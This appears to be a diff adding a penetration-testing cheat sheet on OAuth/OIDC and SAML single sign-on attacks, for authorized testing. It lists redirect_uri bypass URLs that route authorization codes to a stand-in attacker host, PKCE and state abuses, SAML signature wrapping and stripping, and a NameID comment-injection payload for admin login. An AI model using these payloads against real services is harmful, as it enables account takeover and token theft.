@@ -1,0 +1,86 @@
+# OAuth 2.0 / OIDC / SAML SSO Attacks
+# SSO bugs are frequently Critical (full ATO). Map the flow first, then test each
+# parameter. Authorized targets only.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# OAUTH 2.0 / OIDC
+# ══════════════════════════════════════════════════════════════════════════════
+
+# ── redirect_uri validation bypass (steal the code/token) ─────────────────────
+# Trusted: https://target.com/callback . Try:
+https://target.com.evil.com/callback
+https://target.com@evil.com/callback
+https://target.com/callback/../../@evil.com
+https://target.com/callback%2f%2e%2e%2f%40evil.com
+https://target.com/callback/..%2f..%2fredirect?url=https://evil.com
+https://evil.com/callback                       # if any host accepted
+https://target.com/callback?x=https://evil.com   # append
+https://target.com/callback#@evil.com
+https://target.com/callback\@evil.com
+https://subdomain-takeover.target.com/callback   # if a sub is takeable
+# path-based (open redirect on the trusted host relays the code):
+https://target.com/oauth/callback → 302 → https://evil.com   (chain with open_redirect.txt)
+# localhost / port tricks sometimes allowed:
+http://localhost:1337/cb   http://127.0.0.1/cb
+
+# ── state parameter (CSRF / account linking) ──────────────────────────────────
+# Missing state → login CSRF / forced account-link (attach victim's social login
+#   to attacker account, or vice-versa).
+# Reused/predictable state → same.
+# Test: drop &state=, replay an old state, use a fixed value.
+
+# ── response_type / response_mode abuse ───────────────────────────────────────
+response_type=token            # implicit: access token lands in URL fragment → leaks via Referer/history
+response_type=code%20token     # hybrid
+response_mode=form_post / query / fragment    # shift where the secret lands
+
+# ── PKCE downgrade ─────────────────────────────────────────────────────────────
+# Public client that accepts an auth code WITHOUT code_verifier (no S256 enforced)
+# → a stolen code is redeemable. Try omitting code_challenge / sending plain.
+
+# ── scope / consent ────────────────────────────────────────────────────────────
+# Escalate scope the user didn't consent to; re-use a token across clients;
+# prompt=none to silently reauth; skip consent on re-authorization.
+
+# ── code / token theft channels ───────────────────────────────────────────────
+# - Referer leak: code in URL + an off-site resource/link on the callback page.
+# - Open redirect on the client relays ?code= to attacker.
+# - XSS on the SSO or client domain reads the code/fragment.
+# - "Code is single-use" NOT enforced → replay. "Code bound to client_id" not checked.
+
+# ── IdP-specific / misc ────────────────────────────────────────────────────────
+# - client_secret in a public (JS/mobile) client → impersonate the client.
+# - id_token signature (it's a JWT — see jwt.txt: alg:none, RS→HS, jku).
+# - Email not verified but trusted → register victim's email at a lax IdP → ATO.
+# - "Login with X" where X's email is attacker-controlled maps to a target account.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# SAML
+# ══════════════════════════════════════════════════════════════════════════════
+# Decode:  echo 'SAMLResponse...' | base64 -d | xmllint --format -
+# Tool: SAML Raider (Burp) — signature wrapping + cert tricks.
+
+# ── XML Signature Wrapping (XSW1–XSW8) ────────────────────────────────────────
+# Keep the validly-signed assertion but add a second, attacker-controlled
+# assertion/NameID that the app reads while the validator checks the signed one.
+# SAML Raider → "Apply XSW" (try all 8 positions).
+
+# ── Signature stripping / exclusion ───────────────────────────────────────────
+# Remove the <ds:Signature> entirely — does the SP still accept the assertion?
+# Unsigned assertion inside a signed response (or vice-versa)?
+
+# ── NameID / attribute injection ──────────────────────────────────────────────
+# Change <saml:NameID> to admin@target.com (after a signing bypass).
+# XML comment injection in NameID (CVE-2017-11427 class):
+<saml:NameID>admin@target.com<!--comment-->.evil.com</saml:NameID>
+# Parsers that take text before/after the comment differently → log in as admin.
+
+# ── XXE in the SAML parser ─────────────────────────────────────────────────────
+# SAMLResponse is XML → try XXE (see xxe.txt) for file read / SSRF.
+
+# ── Recipient / Destination / Audience / NotOnOrAfter not validated ───────────
+# Replay an assertion to a different SP, after expiry, or to an unintended audience.
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Demonstrate authenticating as another/admin user, or capturing a victim's code/
+# token with a working redirect. Map the exact parameter and the ATO outcome.
